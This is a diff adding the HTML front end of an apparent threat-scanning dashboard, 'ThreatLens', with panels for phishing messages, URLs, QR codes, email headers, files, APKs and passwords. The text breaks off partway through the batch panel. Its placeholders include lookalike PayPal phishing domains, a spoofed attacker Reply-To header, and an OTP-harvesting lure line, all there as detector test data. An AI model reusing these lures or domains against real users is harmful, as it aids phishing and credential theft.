@@ -1,0 +1,2050 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8" />
+  <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+  <title>ThreatLens — Real-Time AI &amp; Heuristic Threat Intelligence</title>
+  <script src="https://cdn.tailwindcss.com/3.4.17"></script>
+  <script src="https://unpkg.com/lucide@0.460.0/dist/umd/lucide.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/jsqr@1.4.0/dist/jsQR.min.js"></script>
+  <script src="https://cdn.jsdelivr.net/npm/qrcode-generator@1.4.4/qrcode.min.js"></script>
+  <link rel="preconnect" href="https://fonts.googleapis.com" />
+  <link rel="preconnect" href="https://fonts.gstatic.com" crossorigin />
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&display=swap" rel="stylesheet" />
+  <style>
+    body {
+      font-family: 'Inter', -apple-system, BlinkMacSystemFont, sans-serif;
+      background-color: #070d1a;
+      color: #e2e8f0;
+      background-image:
+        radial-gradient(at 15% 0%, rgba(14, 165, 233, 0.12) 0px, transparent 50%),
+        radial-gradient(at 85% 10%, rgba(99, 102, 241, 0.10) 0px, transparent 45%);
+    }
+    .glass-panel {
+      background: rgba(15, 23, 42, 0.84);
+      border: 1px solid rgba(51, 65, 85, 0.78);
+      backdrop-filter: blur(14px);
+    }
+    .dropzone-active {
+      border-color: #38bdf8 !important;
+      background-color: rgba(56, 189, 248, 0.08) !important;
+    }
+    .tab-scroll::-webkit-scrollbar {
+      height: 4px;
+    }
+    .tab-scroll::-webkit-scrollbar-thumb {
+      background: rgba(100, 116, 139, 0.4);
+      border-radius: 9999px;
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col antialiased selection:bg-sky-500/30 selection:text-sky-200">
+
+  <!-- Header -->
+  <header class="border-b border-slate-800/80 bg-slate-950/85 sticky top-0 z-30 backdrop-blur-md">
+    <div class="max-w-7xl mx-auto px-4 sm:px-6 py-3.5 flex flex-wrap items-center justify-between gap-3">
+      <div class="flex items-center gap-3">
+        <div class="w-10 h-10 rounded-xl bg-gradient-to-br from-sky-500 to-indigo-600 flex items-center justify-center shadow-lg shadow-sky-500/20">
+          <i data-lucide="shield-check" class="w-5 h-5 text-white"></i>
+        </div>
+        <div>
+          <div class="flex items-center gap-2">
+            <h1 class="text-lg sm:text-xl font-bold tracking-tight text-white leading-tight">ThreatLens</h1>
+            <span class="hidden sm:inline-flex items-center px-2 py-0.5 rounded-full text-[10px] font-bold uppercase tracking-wider bg-sky-500/15 text-sky-300 border border-sky-500/30">v2.1</span>
+          </div>
+          <p class="text-xs text-slate-400">Real-Time AI &amp; Heuristic Threat Intelligence</p>
+        </div>
+      </div>
+
+      <div class="flex flex-wrap items-center gap-2 sm:gap-3">
+        <button id="soundToggleBtn" type="button" class="inline-flex items-center gap-1.5 px-3 py-1.5 rounded-lg text-xs font-medium bg-slate-900 border border-slate-700 text-slate-300 hover:bg-slate-800 hover:text-white transition">
+          <i id="soundIcon" data-lucide="volume-2" class="w-3.5 h-3.5 text-sky-400"></i>
+          <span id="soundLabel">Alert Sound: On</span>
+        </button>
+        <button id="engineStatusBtn" type="button" title="Click to re-check FastAPI backend status" class="inline-flex items-center gap-2 px-3 py-1.5 rounded-lg bg-slate-900 border border-slate-700 text-slate-300 hover:bg-slate-800 text-xs font-medium transition">
+          <span id="engineStatusDot" class="w-2 h-2 rounded-full bg-amber-400 animate-pulse"></span>
+          <span id="engineStatusText">Checking Backend...</span>
+        </button>
+      </div>
+    </div>
+  </header>
+
+  <!-- Main Content -->
+  <main class="flex-1 max-w-7xl w-full mx-auto px-4 sm:px-6 py-6 space-y-6">
+
+    <!-- 4-Card Live Stats Strip -->
+    <section class="grid grid-cols-2 sm:grid-cols-4 gap-3">
+      <div class="glass-panel rounded-xl p-3.5 flex items-center justify-between">
+        <div>
+          <p class="text-xs text-slate-400 font-medium">Total Scans</p>
+          <p id="statTotal" class="text-2xl font-bold text-white mt-0.5">0</p>
+        </div>
+        <div class="w-9 h-9 rounded-lg bg-slate-800 flex items-center justify-center text-sky-400">
+          <i data-lucide="scan-search" class="w-4 h-4"></i>
+        </div>
+      </div>
+      <div class="glass-panel rounded-xl p-3.5 flex items-center justify-between">
+        <div>
+          <p class="text-xs text-slate-400 font-medium">Safe</p>
+          <p id="statSafe" class="text-2xl font-bold text-emerald-400 mt-0.5">0</p>
+        </div>
+        <div class="w-9 h-9 rounded-lg bg-emerald-500/10 flex items-center justify-center text-emerald-400">
+          <i data-lucide="check-circle-2" class="w-4 h-4"></i>
+        </div>
+      </div>
+      <div class="glass-panel rounded-xl p-3.5 flex items-center justify-between">
+        <div>
+          <p class="text-xs text-slate-400 font-medium">Suspicious</p>
+          <p id="statCaution" class="text-2xl font-bold text-amber-400 mt-0.5">0</p>
+        </div>
+        <div class="w-9 h-9 rounded-lg bg-amber-500/10 flex items-center justify-center text-amber-400">
+          <i data-lucide="alert-triangle" class="w-4 h-4"></i>
+        </div>
+      </div>
+      <div class="glass-panel rounded-xl p-3.5 flex items-center justify-between">
+        <div>
+          <p class="text-xs text-slate-400 font-medium">Unsafe / Blocked</p>
+          <p id="statUnsafe" class="text-2xl font-bold text-rose-400 mt-0.5">0</p>
+        </div>
+        <div class="w-9 h-9 rounded-lg bg-rose-500/10 flex items-center justify-center text-rose-400">
+          <i data-lucide="shield-alert" class="w-4 h-4"></i>
+        </div>
+      </div>
+    </section>
+
+    <!-- 9 Interactive Scanner Tabs -->
+    <nav class="tab-scroll flex flex-wrap gap-1.5 p-1.5 rounded-2xl bg-slate-900/90 border border-slate-800" aria-label="Scanner Modules">
+      <button type="button" data-tab="message" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition bg-sky-600 text-white shadow-md shadow-sky-600/20">
+        <i data-lucide="mail-warning" class="w-4 h-4 shrink-0"></i><span>Message &amp; Email</span>
+      </button>
+      <button type="button" data-tab="url" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="link-2" class="w-4 h-4 shrink-0"></i><span>URL Inspector</span>
+      </button>
+      <button type="button" data-tab="qr" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="qr-code" class="w-4 h-4 shrink-0"></i><span>QR Phishing</span>
+      </button>
+      <button type="button" data-tab="headers" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="file-text" class="w-4 h-4 shrink-0"></i><span>Email Header (.eml)</span>
+      </button>
+      <button type="button" data-tab="file" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="file-warning" class="w-4 h-4 shrink-0"></i><span>Virus File (.exe)</span>
+      </button>
+      <button type="button" data-tab="image" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="image-off" class="w-4 h-4 shrink-0"></i><span>Virus Image</span>
+      </button>
+      <button type="button" data-tab="apk" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="smartphone" class="w-4 h-4 shrink-0"></i><span>APK Trojan</span>
+      </button>
+      <button type="button" data-tab="password" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="key-round" class="w-4 h-4 shrink-0"></i><span>Password Check</span>
+      </button>
+      <button type="button" data-tab="batch" class="tab-btn flex items-center gap-1.5 px-3 py-2 rounded-xl text-xs sm:text-sm font-semibold transition text-slate-400 hover:text-white hover:bg-slate-800/70">
+        <i data-lucide="layers" class="w-4 h-4 shrink-0"></i><span>Batch Scanner</span>
+      </button>
+    </nav>
+
+    <!-- Main Workspace Grid -->
+    <div class="grid grid-cols-1 lg:grid-cols-12 gap-6 items-start">
+
+      <!-- Left Column: Input Panels -->
+      <div class="lg:col-span-7 space-y-5">
+
+        <!-- 1. MESSAGE & EMAIL -->
+        <section id="panel-message" class="tab-panel glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="message-square-warning" class="w-5 h-5 text-sky-400"></i>
+              Phishing Message &amp; Email Analyzer
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Detects phishing links, spoofed sender domains, urgency lures, OTP/PIN harvesting, and uses Gemini AI when configured.</p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="text-xs text-slate-400 font-medium">Test samples:</span>
+            <button type="button" id="samplePhishSms" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Phishing Bank SMS</button>
+            <button type="button" id="samplePhishEmail" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-amber-500/15 text-amber-300 border border-amber-500/30 hover:bg-amber-500/25 transition">Fake Prize Email</button>
+            <button type="button" id="sampleSafeMsg" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Safe Message</button>
+          </div>
+
+          <div class="grid grid-cols-1 sm:grid-cols-2 gap-3">
+            <div>
+              <label for="senderInput" class="block text-xs font-medium text-slate-300 mb-1">Sender Email / Number (Optional)</label>
+              <input id="senderInput" type="text" placeholder="e.g. security@paypa1-support.xyz" class="w-full rounded-xl bg-slate-950/90 border border-slate-700/80 px-3.5 py-2 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-sky-500 transition" />
+            </div>
+            <div>
+              <label for="subjectInput" class="block text-xs font-medium text-slate-300 mb-1">Email Subject (Optional)</label>
+              <input id="subjectInput" type="text" placeholder="e.g. URGENT: Your account is suspended" class="w-full rounded-xl bg-slate-950/90 border border-slate-700/80 px-3.5 py-2 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-sky-500 transition" />
+            </div>
+          </div>
+
+          <div>
+            <label for="messageInput" class="block text-xs font-medium text-slate-300 mb-1">Message / Email Content</label>
+            <textarea id="messageInput" rows="6" placeholder="Paste the suspicious message, SMS, or email body here..." class="w-full rounded-xl bg-slate-950/90 border border-slate-700/80 px-3.5 py-2.5 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-sky-500 transition resize-y"></textarea>
+          </div>
+
+          <div class="flex flex-wrap items-center justify-between gap-3 pt-1">
+            <button type="button" id="clearMessageBtn" class="px-3.5 py-2 rounded-xl text-xs font-semibold text-slate-300 bg-slate-800 hover:bg-slate-700 transition">Clear</button>
+            <button type="button" id="scanMessageBtn" class="inline-flex items-center gap-2 px-5 py-2.5 rounded-xl text-sm font-semibold bg-sky-600 hover:bg-sky-500 text-white shadow-lg shadow-sky-600/25 transition">
+              <i data-lucide="shield-check" class="w-4 h-4"></i>
+              Scan Message for Risk
+            </button>
+          </div>
+        </section>
+
+        <!-- 2. URL INSPECTOR -->
+        <section id="panel-url" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="globe-lock" class="w-5 h-5 text-sky-400"></i>
+              URL Inspector &amp; Redirect Analyzer
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Checks raw IPs, punycode homographs, credential masking, high-risk TLDs, plus Google Safe Browsing &amp; VirusTotal when connected.</p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="text-xs text-slate-400 font-medium">Test samples:</span>
+            <button type="button" id="samplePhishUrl" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Phishing Homograph URL</button>
+            <button type="button" id="sampleIpUrl" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-amber-500/15 text-amber-300 border border-amber-500/30 hover:bg-amber-500/25 transition">IP Credential Trap</button>
+            <button type="button" id="sampleSafeUrl" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Safe Official URL</button>
+          </div>
+
+          <div>
+            <label for="urlInput" class="block text-xs font-medium text-slate-300 mb-1">Target URL or Domain</label>
+            <input id="urlInput" type="text" placeholder="e.g. http://paypa1-login.xyz/verify?token=8821" class="w-full rounded-xl bg-slate-950/90 border border-slate-700/80 px-3.5 py-2.5 text-sm font-mono text-white placeholder-slate-500 focus:outline-none focus:border-sky-500 transition" />
+          </div>
+
+          <div class="flex items-center justify-between gap-3 pt-1">
+            <button type="button" id="clearUrlBtn" class="px-3.5 py-2 rounded-xl text-xs font-semibold text-slate-300 bg-slate-800 hover:bg-slate-700 transition">Clear</button>
+            <button type="button" id="scanUrlBtn" class="inline-flex items-center gap-2 px-5 py-2.5 rounded-xl text-sm font-semibold bg-sky-600 hover:bg-sky-500 text-white shadow-lg shadow-sky-600/25 transition">
+              <i data-lucide="search-check" class="w-4 h-4"></i>
+              Inspect URL
+            </button>
+          </div>
+        </section>
+
+        <!-- 3. QR PHISHING (QUISHING) -->
+        <section id="panel-qr" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="qr-code" class="w-5 h-5 text-sky-400"></i>
+              QR Phishing (Quishing) Scanner
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Decodes QR code images locally with <code class="text-sky-300">jsQR</code> and inspects extracted URLs or UPI payment strings for scams.</p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="text-xs text-slate-400 font-medium">Simulate QR code:</span>
+            <button type="button" id="simPhishQrBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Phishing Login QR</button>
+            <button type="button" id="simUpiQrBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-amber-500/15 text-amber-300 border border-amber-500/30 hover:bg-amber-500/25 transition">Suspicious UPI Collect QR</button>
+            <button type="button" id="simSafeQrBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Safe Official QR</button>
+          </div>
+
+          <label id="qrDropzone" for="qrInput" class="flex flex-col items-center justify-center border-2 border-dashed border-slate-700 rounded-2xl p-8 text-center cursor-pointer hover:border-sky-500/70 hover:bg-slate-900/50 transition">
+            <div class="w-12 h-12 rounded-2xl bg-sky-500/10 border border-sky-500/30 flex items-center justify-center text-sky-400 mb-3">
+              <i data-lucide="scan-line" class="w-6 h-6"></i>
+            </div>
+            <p class="text-sm font-semibold text-white">Drop a QR code image or click to upload</p>
+            <p class="text-xs text-slate-400 mt-1">Supports PNG, JPG, WebP — decoded locally before URL inspection</p>
+            <input id="qrInput" type="file" accept="image/*" class="hidden" />
+          </label>
+
+          <div id="qrPreviewBox" class="hidden rounded-xl bg-slate-950/85 border border-slate-800 p-3.5 flex items-center gap-4">
+            <canvas id="qrCanvas" class="w-20 h-20 rounded-lg bg-white p-1 shrink-0"></canvas>
+            <div class="min-w-0 flex-1">
+              <p class="text-xs font-semibold text-slate-400 uppercase tracking-wider">Decoded QR Payload</p>
+              <p id="qrDecodedText" class="text-xs font-mono text-sky-300 break-all mt-1"></p>
+            </div>
+          </div>
+        </section>
+
+        <!-- 4. EMAIL HEADER (.eml) -->
+        <section id="panel-headers" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="mail-search" class="w-5 h-5 text-sky-400"></i>
+              Email Header &amp; .EML Spoof Verifier
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Verifies SPF, DKIM, DMARC results and detects <code class="text-sky-300">From</code> vs. <code class="text-sky-300">Reply-To</code> / <code class="text-sky-300">Return-Path</code> spoofing.</p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="text-xs text-slate-400 font-medium">Test samples:</span>
+            <button type="button" id="sampleSpoofHeaderBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Spoofed SPF/DMARC Fail</button>
+            <button type="button" id="sampleCleanHeaderBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Authenticated Header</button>
+            <label for="emlFileInput" class="cursor-pointer px-2.5 py-1 rounded-lg text-xs font-medium bg-sky-500/15 text-sky-300 border border-sky-500/30 hover:bg-sky-500/25 transition">Upload .EML File</label>
+            <input id="emlFileInput" type="file" accept=".eml,.txt" class="hidden" />
+          </div>
+
+          <div>
+            <label for="rawHeadersInput" class="block text-xs font-medium text-slate-300 mb-1">Raw Email Headers / .EML Source</label>
+            <textarea id="rawHeadersInput" rows="7" placeholder="Authentication-Results: mx.google.com; spf=fail; dkim=fail; dmarc=fail&#10;From: security@paypal.com&#10;Reply-To: attacker@mail-verify.xyz" class="w-full rounded-xl bg-slate-950/90 border border-slate-700/80 px-3.5 py-2.5 text-xs font-mono text-white placeholder-slate-500 focus:outline-none focus:border-sky-500 transition resize-y"></textarea>
+          </div>
+
+          <div class="flex items-center justify-between gap-3 pt-1">
+            <button type="button" id="clearHeadersBtn" class="px-3.5 py-2 rounded-xl text-xs font-semibold text-slate-300 bg-slate-800 hover:bg-slate-700 transition">Clear</button>
+            <button type="button" id="scanHeadersBtn" class="inline-flex items-center gap-2 px-5 py-2.5 rounded-xl text-sm font-semibold bg-sky-600 hover:bg-sky-500 text-white shadow-lg shadow-sky-600/25 transition">
+              <i data-lucide="file-check-2" class="w-4 h-4"></i>
+              Verify Email Headers
+            </button>
+          </div>
+        </section>
+
+        <!-- 5. VIRUS FILE SCANNER -->
+        <section id="panel-file" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="file-code-2" class="w-5 h-5 text-sky-400"></i>
+              Virus File &amp; .EXE Malware Scanner
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Inspects magic bytes, extension spoofing, RLO tricks, Shannon entropy, PE/script payloads, plus VirusTotal multi-AV scan when live.</p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="text-xs text-slate-400 font-medium">Simulate test file:</span>
+            <button type="button" id="simInfectedFileBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Disguised .EXE in .PDF</button>
+            <button type="button" id="simTrojanExeBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-amber-500/15 text-amber-300 border border-amber-500/30 hover:bg-amber-500/25 transition">Suspicious .EXE Dropper</button>
+            <button type="button" id="simCleanFileBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Clean Document</button>
+          </div>
+
+          <label id="fileDropzone" for="fileInput" class="flex flex-col items-center justify-center border-2 border-dashed border-slate-700 rounded-2xl p-8 text-center cursor-pointer hover:border-sky-500/70 hover:bg-slate-900/50 transition">
+            <div class="w-12 h-12 rounded-2xl bg-sky-500/10 border border-sky-500/30 flex items-center justify-center text-sky-400 mb-3">
+              <i data-lucide="upload-cloud" class="w-6 h-6"></i>
+            </div>
+            <p class="text-sm font-semibold text-white">Drop any file here or click to browse</p>
+            <p class="text-xs text-slate-400 mt-1">EXE, DLL, BAT, PS1, PDF, DOCX, ZIP, JS — static + VirusTotal cloud inspection</p>
+            <input id="fileInput" type="file" class="hidden" />
+          </label>
+
+          <div id="selectedFileInfo" class="hidden rounded-xl bg-slate-950/80 border border-slate-800 p-3.5 flex items-center justify-between gap-3">
+            <div class="flex items-center gap-3 min-w-0">
+              <i data-lucide="file" class="w-5 h-5 text-sky-400 shrink-0"></i>
+              <div class="min-w-0">
+                <p id="selectedFileName" class="text-sm font-semibold text-white truncate"></p>
+                <p id="selectedFileMeta" class="text-xs text-slate-400"></p>
+              </div>
+            </div>
+            <button type="button" id="rescanFileBtn" class="px-3 py-1.5 rounded-lg text-xs font-semibold bg-sky-600 hover:bg-sky-500 text-white shrink-0 transition">Re-scan</button>
+          </div>
+        </section>
+
+        <!-- 6. VIRUS IMAGE SCANNER -->
+        <section id="panel-image" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="scan-eye" class="w-5 h-5 text-sky-400"></i>
+              Virus-Injected Image &amp; Steganography Scanner
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Detects hidden payloads after PNG <code class="text-sky-300">IEND</code> or JPEG <code class="text-sky-300">FF D9</code>, polyglot ZIPs, SVG XSS, and EXIF code injection.</p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="text-xs text-slate-400 font-medium">Simulate test image:</span>
+            <button type="button" id="simInfectedImageBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Virus-Injected PNG (Trailing PK)</button>
+            <button type="button" id="simSvgXssBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-amber-500/15 text-amber-300 border border-amber-500/30 hover:bg-amber-500/25 transition">XSS Payload SVG</button>
+            <button type="button" id="simCleanImageBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Clean PNG Image</button>
+          </div>
+
+          <label id="imageDropzone" for="imageInput" class="flex flex-col items-center justify-center border-2 border-dashed border-slate-700 rounded-2xl p-8 text-center cursor-pointer hover:border-sky-500/70 hover:bg-slate-900/50 transition">
+            <div class="w-12 h-12 rounded-2xl bg-indigo-500/10 border border-indigo-500/30 flex items-center justify-center text-indigo-400 mb-3">
+              <i data-lucide="image-plus" class="w-6 h-6"></i>
+            </div>
+            <p class="text-sm font-semibold text-white">Drop an image here or click to inspect</p>
+            <p class="text-xs text-slate-400 mt-1">Supports PNG, JPG/JPEG, GIF, WebP, BMP, SVG</p>
+            <input id="imageInput" type="file" accept="image/*,.svg" class="hidden" />
+          </label>
+
+          <div id="imagePreviewBox" class="hidden rounded-xl bg-slate-950/80 border border-slate-800 p-3.5 flex items-center gap-4">
+            <img id="imagePreviewThumb" src="" alt="Scanned image preview" class="w-16 h-16 rounded-lg object-cover border border-slate-700 bg-slate-900 shrink-0" />
+            <div class="min-w-0 flex-1">
+              <p id="selectedImageName" class="text-sm font-semibold text-white truncate"></p>
+              <p id="selectedImageMeta" class="text-xs text-slate-400 mt-0.5"></p>
+            </div>
+          </div>
+        </section>
+
+        <!-- 7. APK TROJAN SCANNER -->
+        <section id="panel-apk" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="smartphone" class="w-5 h-5 text-sky-400"></i>
+              Android APK Trojan Permission Scanner
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Extracts ASCII &amp; UTF-16LE manifest strings from <code class="text-sky-300">.apk</code> packages to catch OTP stealers, screen overlays, and accessibility abuse.</p>
+          </div>
+
+          <div class="flex flex-wrap items-center gap-2">
+            <span class="text-xs text-slate-400 font-medium">Simulate test APK:</span>
+            <button type="button" id="simTrojanApkBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Banking Trojan APK</button>
+            <button type="button" id="simCleanApkBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Clean Utility APK</button>
+          </div>
+
+          <label id="apkDropzone" for="apkInput" class="flex flex-col items-center justify-center border-2 border-dashed border-slate-700 rounded-2xl p-8 text-center cursor-pointer hover:border-sky-500/70 hover:bg-slate-900/50 transition">
+            <div class="w-12 h-12 rounded-2xl bg-emerald-500/10 border border-emerald-500/30 flex items-center justify-center text-emerald-400 mb-3">
+              <i data-lucide="package-search" class="w-6 h-6"></i>
+            </div>
+            <p class="text-sm font-semibold text-white">Drop an .APK file here or click to analyze</p>
+            <p class="text-xs text-slate-400 mt-1">Inspects AndroidManifest strings (UTF-16LE + ASCII) &amp; VirusTotal hash</p>
+            <input id="apkInput" type="file" accept=".apk,.zip" class="hidden" />
+          </label>
+        </section>
+
+        <!-- 8. PASSWORD CHECK -->
+        <section id="panel-password" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="key-round" class="w-5 h-5 text-sky-400"></i>
+              Password Entropy &amp; Breach Exposure Checker
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Computes offline crack-resistance entropy and optionally checks Have I Been Pwned via privacy-safe k-Anonymity (only first 5 chars of SHA-1 leave your browser).</p>
+          </div>
+
+          <div class="space-y-3">
+            <label for="passwordInput" class="block text-xs font-medium text-slate-300">Enter Password to Evaluate (Never Stored or Logged)</label>
+            <div class="relative">
+              <input id="passwordInput" type="password" autocomplete="off" placeholder="Type or paste a password to test..." class="w-full rounded-xl bg-slate-950/90 border border-slate-700/80 pl-3.5 pr-20 py-2.5 text-sm text-white placeholder-slate-500 focus:outline-none focus:border-sky-500 transition" />
+              <button type="button" id="togglePwdVisBtn" class="absolute right-2.5 top-1/2 -translate-y-1/2 px-2 py-1 rounded-lg text-xs text-slate-400 hover:text-white bg-slate-800/80 transition">Show</button>
+            </div>
+
+            <label class="inline-flex items-center gap-2 text-xs text-slate-300 cursor-pointer select-none">
+              <input id="hibpCheckToggle" type="checkbox" checked class="rounded border-slate-600 bg-slate-900 text-sky-500 focus:ring-sky-500" />
+              <span>Verify against Have I Been Pwned (k-Anonymity 5-char SHA-1 prefix)</span>
+            </label>
+          </div>
+
+          <div class="flex flex-wrap items-center justify-between gap-3 pt-1">
+            <div class="flex gap-2">
+              <button type="button" id="sampleWeakPwdBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-rose-500/15 text-rose-300 border border-rose-500/30 hover:bg-rose-500/25 transition">Weak Sample</button>
+              <button type="button" id="sampleStrongPwdBtn" class="px-2.5 py-1 rounded-lg text-xs font-medium bg-emerald-500/15 text-emerald-300 border border-emerald-500/30 hover:bg-emerald-500/25 transition">Strong Sample</button>
+            </div>
+            <button type="button" id="scanPasswordBtn" class="inline-flex items-center gap-2 px-5 py-2.5 rounded-xl text-sm font-semibold bg-sky-600 hover:bg-sky-500 text-white shadow-lg shadow-sky-600/25 transition">
+              <i data-lucide="lock" class="w-4 h-4"></i>
+              Check Password Strength
+            </button>
+          </div>
+        </section>
+
+        <!-- 9. BATCH SCANNER -->
+        <section id="panel-batch" class="tab-panel hidden glass-panel rounded-2xl p-5 sm:p-6 space-y-4">
+          <div>
+            <h2 class="text-base sm:text-lg font-bold text-white flex items-center gap-2">
+              <i data-lucide="layers" class="w-5 h-5 text-sky-400"></i>
+              Batch Threat Scanner (URLs, Messages &amp; Multiple Files)
+            </h2>
+            <p class="text-xs text-slate-400 mt-0.5">Scan multiple URLs/messages (one per line) or upload multiple files simultaneously.</p>
+          </div>
+
+          <div>
+            <div class="flex items-center justify-between mb-1">
+              <label for="batchTextInput" class="text-xs font-medium text-slate-300">URLs or Messages (One Per Line)</label>
+              <button type="button" id="sampleBatchBtn" class="text-xs text-sky-400 hover:text-sky-300 font-medium">Load Sample Batch</button>
+            </div>
+            <textarea id="batchTextInput" rows="4" placeholder="https://google.com&#10;http://paypa1-verify.xyz/login&#10;URGENT: Share your OTP within 24 hours at bit.ly/3fake" class="w-full rounded-xl bg-slate-950/90 border border-slate-700/80 px-3.5 py-2.5 text-xs font-mono text-white placeholder-slate-500 focus:outline-none focus:border-sky-500 transition resize-y"></textarea>
+          </div>
+
+          <div class="flex flex-wrap items-center justify-between gap-3">
+            <label for="batchFilesInput" class="cursor-pointer inline-flex items-center gap-2 px-3.5 py-2 rounded-xl text-xs font-semibold bg-slate-800 hover:bg-slate-700 text-slate-200 border border-slate-700 transition">
+              <i data-lucide="files" class="w-4 h-4 text-sky-400"></i>
+              <span>Scan Multiple Files</span>
+              <input id="batchFilesInput" type="file" multiple class="hidden" />
+            </label>
+            <button type="button" id="runBatchTextBtn" class="inline-flex items-center gap-2 px-5 py-2.5 rounded-xl text-sm font-semibold bg-sky-600 hover:bg-sky-500 text-white shadow-lg shadow-sky-600/25 transition">
+              <i data-lucide="play" class="w-4 h-4"></i>
+              Run Batch Text/URL Scan
+            </button>
+          </div>
+
